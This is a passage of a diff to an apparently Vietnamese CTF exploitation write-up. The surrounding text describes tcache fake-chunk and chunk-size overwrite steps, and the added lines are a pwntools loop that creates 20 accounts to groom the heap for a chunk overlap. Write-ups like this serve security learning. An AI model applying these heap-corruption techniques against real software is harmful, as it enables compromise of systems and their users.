@@ -118,6 +118,17 @@ Như hình trên là 2 tài khoản đầu vừa tạo và free được đưa v
 Đưa địa chỉ `0x57894ee70340` vào làm fake chunk trong tcache bins. Từ đó ghi đè được chunk size của chunk nằm sau đó
 thành hơn 0x411 để vượt quá sức chứa tcache bins và fast bins. 
 
+Tạo 20 tài khoản để tí nữa thực hiện chunk overlap.
+```py
+for i in range(20):
+    p.sendlineafter(b'choice:',b'1')
+    p.sendafter(b'username:',f'{i}'.encode())
+    p.sendafter(b'password:',f'{i}'.encode())
+    p.sendafter(b'number:',f'{i}'.encode())
+    p.sendlineafter(b'balance:',f'{i}'.encode())
+    p.sendlineafter(b'(MB):',f'{i}'.encode())
+    p.sendlineafter(b'minutes:',f'{i}'.encode())
+```
 Free 2 tài khoản để lúc sau thực hiện fake chunk:
 ```py
 for i in range(2):
